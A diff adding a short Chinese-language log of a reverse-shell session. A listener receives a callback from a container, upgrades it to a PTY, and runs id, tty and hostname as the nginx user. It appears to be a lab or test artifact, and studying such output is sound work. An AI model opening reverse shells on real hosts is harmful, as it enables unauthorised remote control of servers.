@@ -1,0 +1,15 @@
+[*] 监听 172.17.0.1:4488 ...
+[+] SHELL 回连：172.17.0.2:52178
+[*] PTY 升级 ...
+[*] PTY: /dev/pts/0
+
+[$] id
+    uid=101(nginx) gid=101(nginx) groups=101(nginx)
+
+[$] tty
+    /dev/pts/0
+
+[$] hostname
+    391201778c56
+
+[*] 完成
